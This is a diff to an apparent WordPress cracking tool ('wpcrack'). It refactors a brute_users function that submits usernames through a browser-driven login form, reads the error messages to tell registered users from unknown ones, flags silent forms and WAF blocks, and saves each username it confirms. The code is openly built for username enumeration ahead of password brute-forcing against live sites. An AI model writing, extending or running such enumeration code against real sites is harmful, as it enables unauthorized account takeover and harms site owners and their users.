@@ -30,7 +30,7 @@ from wpcrack.core.core import (
         )
 from wpcrack.core.driver_firefox import driver_firefox
 from wpcrack.triggers import (
-        trigger_user_unknown, 
+        trigger_silent_form, 
         trigger_user_known,
         trigger_incorrect_password,
         trigger_waf,
@@ -97,32 +97,27 @@ def brute_users(data:dict[str]):
                     recording_user(file_name=result_file_name, user=user)
                     continue
             
-            for user_unknown in trigger_user_unknown:
-                trigger = user_unknown.replace("[USER]", user)
-                if trigger in error:
-                    print(
-                            f"| {RED}The form does not disclose "
-                            f"the presence of a user on the site{RESET}\n"
-                            f"| Trigger: {RED}{BOLD}{trigger}{RESET}"
-                            )
-                    break
-            
-            for user_known in trigger_user_known:
-                trigger = user_known.replace("[USER]", user)
-                if trigger in error:
-                    print(
-                            f"| {RED}User {BOLD}{user}{RESET} {RED}"
-                            f"is not registered on this site{RESET}"
-                            )
-            for incorrect_password in trigger_incorrect_password:
-                trigger = incorrect_password.replace(
-                        "[USER]", user
+            triggers = [trigger.replace(
+                "[USER]", user
+                ) for trigger in trigger_silent_form]
+            if any(trigger in error for trigger in triggers):
+                print(
+                        f"| {RED}silent form...{RESET}"
                         )
-                if trigger in error:
-                    print(
-                            f"| {GREEN}USER FOUND: {BOLD}{user}{RESET}"
-                            )
-                    recording_user(file_name=result_file_name, user=user)
+                break
+            
+            triggers = [trigger.replace(
+                "[USER]", user
+                ) for trigger in trigger_user_known]
+            if any(trigger in error for trigger in triggers):
+                print(f"| {RED}User not found: {BOLD}{user}{RESET}")
+            
+            triggers = [trigger.replace(
+                "[USER]", user
+                ) for trigger in trigger_incorrect_password]
+            if any(trigger in error for trigger in triggers):
+                print(f"| {GREEN}USER FOUND: {BOLD}{user}{RESET}")
+                recording_user(file_name=result_file_name, user=user)
     
     except KeyboardInterrupt:
         sys.exit(f"\n{RED}Exit...{RESET}")
